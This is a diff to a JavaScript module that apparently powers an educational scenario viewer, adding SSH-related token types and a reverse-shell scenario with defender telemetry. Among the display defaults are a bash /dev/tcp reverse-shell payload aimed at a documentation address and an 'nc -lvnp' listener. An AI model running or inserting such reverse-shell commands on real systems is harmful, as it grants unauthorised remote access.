@@ -116,6 +116,24 @@ export const KINDS = {
   dnsacl: { label: 'BIND ACL',                    chip: 'ACL',      cls: 'k-acl' },
   bindpolicy: { label: 'DNSSEC policy',           chip: 'policy',   cls: 'k-config' },
   dnserror: { label: 'DNS error',                 chip: 'SERVFAIL', cls: 'k-finding' },
+  fingerprint: { label: 'Key fingerprint',        chip: 'SHA256',   cls: 'k-claims' },
+  sshkey: { label: 'SSH key',                     chip: 'key',      cls: 'k-jwk' },
+  sshconfig: { label: 'ssh_config',               chip: 'ssh_config', cls: 'k-config' },
+  sshdconfig: { label: 'sshd_config',             chip: 'sshd_config', cls: 'k-config' },
+  knownhosts: { label: 'known_hosts',             chip: 'known_hosts', cls: 'k-config' },
+  authorizedkeys: { label: 'authorized_keys',     chip: 'authorized_keys', cls: 'k-config' },
+  sshsession: { label: 'SSH session',             chip: 'session',  cls: 'k-session' },
+  sshcerta: { label: 'SSH certificate',           chip: 'cert',     cls: 'k-cert' },
+  forward: { label: 'Port forward',               chip: 'forward',  cls: 'k-network' },
+  payload: { label: 'Payload',                    chip: 'payload',  cls: 'k-workflow' },
+  listener: { label: 'Listener',                  chip: 'listener', cls: 'k-server' },
+  shell: { label: 'Shell session',                chip: 'shell',    cls: 'k-container' },
+  pty: { label: 'PTY state',                      chip: 'PTY',      cls: 'k-session' },
+  fd: { label: 'File descriptors',                chip: 'fd 0/1/2', cls: 'k-config' },
+  process: { label: 'Process',                    chip: 'pid',      cls: 'k-vm' },
+  netconn: { label: 'Network connection',         chip: 'socket',   cls: 'k-request' },
+  firewall: { label: 'Firewall / NAT rule',       chip: 'firewall', cls: 'k-acl' },
+  evidence: { label: 'Evidence',                  chip: 'evidence', cls: 'k-finding' },
 };
 
 export const STORES = {
@@ -159,6 +177,19 @@ export const STORES = {
   dnssec:   { label: 'DNSSEC keys & trust',  hint: 'DNSKEY, DS, RRSIG, NSEC3 and trust anchors' },
   transfer: { label: 'Transfers & updates',  hint: 'NOTIFY, AXFR/IXFR, TSIG, journal and dynamic updates' },
   dnslogs:  { label: 'DNS logs & metrics',   hint: 'query, security, xfer, dnssec and update channels' },
+  ca:       { label: 'SSH CA / trust',       hint: 'signing keys, principals, validity and revocation' },
+  agent:    { label: 'ssh-agent',            hint: 'loaded private keys and the agent socket' },
+  sshnet:   { label: 'SSH transport',        hint: 'TCP 22, version exchange, KEX and encrypted packets' },
+  bastion:  { label: 'Jump host',            hint: 'ProxyJump endpoint, sshd policy and audit' },
+  sshd:     { label: 'SSH server',           hint: 'sshd_config, host keys, authorized keys and sessions' },
+  sshaudit: { label: 'SSH logs & audit',     hint: 'auth.log, journald, failed logins and session records' },
+  target:   { label: 'Target host',          hint: 'service, shell process, file descriptors and TTY' },
+  operator: { label: 'Operator workstation', hint: 'listener, notes, capture and authorization' },
+  relay:    { label: 'Relay / public host',  hint: 'internet-facing listener or SSH remote forward' },
+  egress:   { label: 'NAT & firewall',       hint: 'outbound path, inbound policy and address translation' },
+  defender: { label: 'Defender / telemetry', hint: 'EDR, auditd, process tree and network flow evidence' },
+  evidence: { label: 'Evidence & logs',      hint: 'timeline, packet capture, audit records and notes' },
+  shellsession: { label: 'Shell & PTY state', hint: 'shell process, descriptors, terminal mode and job control' },
 };
 
 /** Turn a scenario token definition into a concrete, displayable token. */
@@ -335,6 +366,60 @@ export function materialize(item, ctx = {}) {
       break;
     case 'host':
       out.value = item.value || 'esxi01 · 2 sockets · 24 pCPUs · 512 GB\nVMkernel · vSwitch · vSCSI · NMP';
+      break;
+    case 'fingerprint':
+      out.value = item.value || `SHA256:${pseudo(seed, 43)} lab@example.com (ED25519)`;
+      break;
+    case 'sshkey':
+      out.value = item.value || `ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAI${pseudo(seed, 32)} lab@example.com`;
+      break;
+    case 'sshconfig':
+      out.value = item.value || 'Host lab-db\n  HostName db.example.com\n  User deploy\n  IdentityFile ~/.ssh/id_ed25519_lab\n  IdentitiesOnly yes\n';
+      break;
+    case 'sshdconfig':
+      out.value = item.value || 'PermitRootLogin no\nPasswordAuthentication no\nKbdInteractiveAuthentication no\nAllowTcpForwarding no\n';
+      break;
+    case 'knownhosts':
+      out.value = item.value || '[ssh.example.com]:22 ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAI...\n# SHA256:... (hashed host entry)';
+      break;
+    case 'authorizedkeys':
+      out.value = item.value || 'restrict,command="/usr/local/bin/backup" ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAI... backup@example.com';
+      break;
+    case 'sshsession':
+      out.value = item.value || 'SSH-2.0-OpenSSH_9.8\nsession channel 0 · pty-req · shell\nclient 198.51.100.23:51544';
+      break;
+    case 'sshcerta':
+      out.value = item.value || 'ssh-ed25519-cert-v01@openssh.com AAAAIHNzaC1lZDI1...\nprincipals="deploy" valid: 2026-12-03T08:00Z..2026-12-03T09:00Z';
+      break;
+    case 'forward':
+      out.value = item.value || '127.0.0.1:5433 → db.internal:5432\nssh channel 2 · direct-tcpip · open';
+      break;
+    case 'payload':
+      out.value = item.value || 'bash -i >& /dev/tcp/198.51.100.20/4443 0>&1';
+      break;
+    case 'listener':
+      out.value = item.value || 'nc -lvnp 4443\nlistening on 0.0.0.0:4443 (lab only)';
+      break;
+    case 'shell':
+      out.value = item.value || 'uid=1000(svc) gid=1000(svc) groups=1000(svc)\n/bin/bash · pid 4211 · ppid 4102';
+      break;
+    case 'pty':
+      out.value = item.value || 'TERM=xterm-256color · rows=40 · cols=120\nforeground pgid 4211 · echo off · raw mode';
+      break;
+    case 'fd':
+      out.value = item.value || '0 -> socket:[40211]\n1 -> socket:[40211]\n2 -> socket:[40211]\n3 -> /dev/pts/0';
+      break;
+    case 'process':
+      out.value = item.value || 'pid 4211 · ppid 4102 · user www-data\n/bin/bash -i';
+      break;
+    case 'netconn':
+      out.value = item.value || '198.51.100.23:51544 -> 203.0.113.10:4443 ESTABLISHED\nproto tcp · bytes_out 18432 · bytes_in 2201';
+      break;
+    case 'firewall':
+      out.value = item.value || 'allow tcp/443,8443 outbound\nallow tcp/4443 outbound (lab exception)\ndeny inbound new sessions';
+      break;
+    case 'evidence':
+      out.value = item.value || '2026-12-03T09:14:02Z auditd EXECVE pid=4211 ppid=4102\n2026-12-03T09:14:03Z netflow 198.51.100.23:51544 -> 203.0.113.10:4443';
       break;
     default:
       out.value = String(item.value ?? pseudo(seed, 32));
